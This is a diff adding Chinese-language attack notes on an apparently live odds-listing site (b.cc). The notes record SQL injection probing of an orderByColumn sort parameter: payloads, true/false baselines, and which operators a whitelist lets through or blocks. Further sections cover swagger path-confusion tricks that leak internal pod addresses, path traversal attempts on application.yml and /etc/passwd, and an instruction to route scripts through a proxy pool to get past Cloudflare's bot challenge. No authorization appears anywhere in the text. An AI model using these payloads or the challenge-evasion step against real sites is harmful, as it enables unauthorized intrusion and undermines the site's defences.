@@ -1,0 +1,29 @@
+# 结论（confirmed，2026-11-14）
+/odds/list 的 orderByColumn 在「无括号」约束下已彻底穷尽，**不存在第四态**，报错型注入不成立。
+
+## 三态基线
+- 真：`czbh like 0x31 and 1` → data md5 63869e2b82 / dlen 3083
+- 假 / orderByColumn 空串 / 无排序：`czbh like 0x31 and 0` → 224dd61b38 / dlen 2571
+- 拒绝：任何非法变体 → HTTP200 + 20 字节 `{"encryptedResp":""}`（白名单拒绝与 SQL 报错塌缩为同一响应，无法区分）
+
+## 放行（返回 DATA）
+`and not 0x0` / `and not 0x31`（NOT 可用）、`and 0x31`、`and true`、`and false`、`and binary czbh like 0x31`（BINARY）、`sounds like`、niladic `current_user`/`current_date`、`is [not] null` / `between 0x30 and 0x7a`（全行同值→tie，退化为基线）、列序号 `1`/`2`/`3`（356e5fc726 / f27b0d4998 / 224dd61b）、逗号多键 `czbh like 0x31, czbh`（1a6eb63cc3）。
+
+## 拒绝（20 字节空体）
+`regexp`、`rlike`、`union select`、`collate`（LIKE…COLLATE）、`div 0x0` 单独、无括号函数名 `char_length 0x31`/`ascii 0x31`、列序号 `99`、`czbh 0x31 and 1`、`exists`、`in`；
+**括号是应用层白名单级拦截**：SQL 合法的 `czbh like 0x31 and (0x31)` 与 `(current_user)` 同样返回 20 字节空体，而同轮 ctrl 仍为真分支 → EXISTS/IN(子查询)/UNION 不可达。
+
+## 唯一新增数据态来自 NULL 语义
+`czbh like 0x31 and 1 div 0`（成立行=NULL、其余=0）、`czbh collate utf8mb4_bin`、`czbh like 0x31 xor 1` 均得 fa5b0c4f3b —— 证明表达式在 MySQL 内求值并影响排序，但不含库名/表名/版本/列名。
+
+## 零泄漏验证
+对全部响应 grep -i 'sql|xpath|syntax|unknown column|exception|jdbc|mysql' = 0 命中；extractvalue/updatexml 必须带括号，语法通道不可达。
+
+## 静态/诊断面（同一意图）
+- `webjars;.x/swagger-ui/swagger-initializer.js;.yaml` → 200/539B，仍是 stock petstore 模板，无 config 泄露；`swagger-ui;.x/index.html` → 200/734B 标准 UI。
+- `/v3/api-docs.yaml?group=default` 与 `?group=x` 完全同 md5（group 参数无效，只有一份文档）。
+- `/v3/api-docs;.yaml/swagger-config` → 200/160B，内网地址由 10.182.0.36:9203 轮换为 10.182.0.23:9203（不同 pod）。
+- 路径穿越：`/webjars/../application.yml` 被归一为 `/application.yml` → timestamp 404；`..%2f` → 404/0B；`/etc/passwd` → SPA 667B。**无本地文件读取面**。
+
+## 环境提示
+本机 --noproxy 直连出口对 b.cc 全路径返回 429 cf-mitigated JS 挑战；走平台代理池（trust_env=True，127.0.0.1:21111）即 200。访问 b.cc 的脚本必须 trust_env=True。
